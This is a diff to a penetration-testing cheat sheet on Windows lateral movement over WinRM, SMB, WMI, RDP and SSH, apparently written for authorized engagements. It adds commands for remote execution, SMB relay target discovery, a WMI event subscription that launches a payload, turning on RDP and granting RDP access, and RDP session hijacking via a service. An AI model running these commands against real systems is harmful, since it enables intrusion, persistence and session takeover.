@@ -7,16 +7,20 @@ Use the least invasive remote-management path that proves access.
 ## 1. WinRM (Ports `5985` / `5986`)
 
 ```bash
-# NetExec validation & single commands
+# Check availability & validate credentials
+nmap -p 5985,5986 <TARGET_IP>
 nxc winrm <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>'
 nxc winrm <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -x 'whoami'
 nxc winrm <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -X 'Get-Process'
 
-# evil-winrm (password, SSL, Kerberos, upload/download, PS scripts)
+# evil-winrm (password, SSL, Kerberos, upload/download, PS script directory)
 evil-winrm -i <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>'
 evil-winrm -i <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -S
 KRB5CCNAME='<CCACHE_FILE>' evil-winrm -i <TARGET_HOST> -u '<USERNAME>' -r '<DOMAIN>'
 evil-winrm -i <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -s /opt/PowerSploit/
+# Inside evil-winrm:
+# upload <LOCAL_FILE> C:\Windows\Temp\<REMOTE_FILE>
+# download C:\Windows\Temp\<REMOTE_FILE> <LOCAL_FILE>
 ```
 
 ```cmd
@@ -27,6 +31,8 @@ winrs -r:<TARGET_IP> -u:<DOMAIN>\<USERNAME> -p:<PASSWORD> "whoami"
 # PowerShell Remoting (Invoke-Command / New-PSSession)
 $cred = New-Object System.Management.Automation.PSCredential('<DOMAIN>\<USERNAME>', (ConvertTo-SecureString '<PASSWORD>' -AsPlainText -Force))
 Invoke-Command -ComputerName <TARGET_IP> -Credential $cred -ScriptBlock { whoami; hostname }
+Invoke-Command -ComputerName <TARGET_IP> -Credential $cred -FilePath 'C:\local\script.ps1'
+
 $session = New-PSSession -ComputerName <TARGET_IP> -Credential $cred
 Enter-PSSession -Session $session
 Copy-Item -Path 'C:\local\file.exe' -Destination 'C:\Windows\Temp\file.exe' -ToSession $session
@@ -37,13 +43,18 @@ Copy-Item -Path 'C:\local\file.exe' -Destination 'C:\Windows\Temp\file.exe' -ToS
 ## 2. SMB Execution (Port `445`)
 
 ```bash
-# NetExec SMB command execution & file upload
+# List shares & find unsigned SMB targets
+nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --shares
+nxc smb <SUBNET>/24 --gen-relay-list unsigned_targets.txt
+
+# NetExec SMB execution & file upload
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -x 'whoami'
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' -X 'Get-Process'
 nxc smb <SUBNET>/24 -u '<USERNAME>' -p '<PASSWORD>' --exec-method smbexec -x 'whoami'
 nxc smb <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>' --put-file <LOCAL_FILE> '\Windows\Temp\<REMOTE_FILE>'
 
 # Impacket SMB tools (PsExec = noisy service binary; SMBExec = no binary; ATExec = scheduled task)
+impacket-smbclient '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
 impacket-psexec '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
 impacket-smbexec '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'
 impacket-atexec '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>' 'whoami'
@@ -77,6 +88,15 @@ Invoke-WmiMethod -Class Win32_Process -Name Create -ArgumentList 'cmd.exe /c who
 $session = New-CimSession -ComputerName <TARGET_IP> -Credential $cred
 Invoke-CimMethod -CimSession $session -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd.exe /c whoami'}
 Get-CimInstance -CimSession $session -ClassName Win32_Process | Select-Object Name, ProcessId
+
+# Remote WMI Event Subscription (triggers on matching WQL event; clean up filter/consumer/binding after test)
+$Filter = Set-WmiInstance -Namespace root\subscription -Class __EventFilter -Arguments @{
+    Name = '<FILTER_NAME>'; QueryLanguage = 'WQL'
+    Query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'"
+} -ComputerName <TARGET_IP> -Credential $cred
+$Consumer = Set-WmiInstance -Namespace root\subscription -Class CommandLineEventConsumer -Arguments @{
+    Name = '<CONSUMER_NAME>'; CommandLineTemplate = 'C:\Windows\Temp\<PAYLOAD>.exe'
+} -ComputerName <TARGET_IP> -Credential $cred
 ```
 
 ---
@@ -110,20 +130,32 @@ $item.Document.Application.ShellExecute('cmd.exe', '/c <COMMAND>', 'C:\Windows\S
 ## 5. RDP (Port `3389`)
 
 ```bash
+nmap -p 3389 --script rdp-enum-encryption <TARGET_IP>
 nxc rdp <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>'
 xfreerdp /u:'<DOMAIN>\<USERNAME>' /p:'<PASSWORD>' /v:<TARGET_IP> /cert:ignore
+rdesktop -u '<USERNAME>' -p '<PASSWORD>' <TARGET_IP>
+```
+
+```powershell
+# Check RDP via WMI
+Get-WmiObject -Class Win32_TerminalServiceSetting -Namespace root\cimv2\TerminalServices | Select-Object AllowTSConnections
 ```
 
 ```cmd
+mstsc /v:<TARGET_IP>
+
 :: Check & enable RDP + Restricted Admin Mode (requires Admin; clean up after engagement)
 reg query "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections
 reg add "HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
 netsh advfirewall firewall set rule group="remote desktop" new enable=Yes
+net localgroup "Remote Desktop Users" <USERNAME> /add
 reg add HKLM\System\CurrentControlSet\Control\Lsa /t REG_DWORD /v DisableRestrictedAdmin /d 0x0 /f
 
 :: RDP Session Hijacking (SYSTEM only)
 query session /server:<TARGET_IP>
 tscon <SESSION_ID> /dest:<OUR_SESSION_NAME>
+sc create hijack binPath= "cmd /k tscon <SESSION_ID> /dest:rdp-tcp#<OUR_ID>"
+sc start hijack
 ```
 
 ---
@@ -131,13 +163,15 @@ tscon <SESSION_ID> /dest:<OUR_SESSION_NAME>
 ## 6. SSH (Port `22`)
 
 ```bash
+nmap -p 22 <TARGET_IP>
 nxc ssh <TARGET_IP> -u '<USERNAME>' -p '<PASSWORD>'
 ssh '<DOMAIN>\<USERNAME>@<TARGET_IP>'
 ssh -i <PRIVATE_KEY> '<USERNAME>@<TARGET_IP>'
+ssh '<USERNAME>@<TARGET_IP>' 'whoami && hostname'
 ```
 
 ```powershell
-# Key paths on Windows OpenSSH:
+# Key paths on Windows OpenSSH (inspect or add authorized key):
 # C:\Users\<USERNAME>\.ssh\authorized_keys
 # C:\ProgramData\ssh\administrators_authorized_keys
 
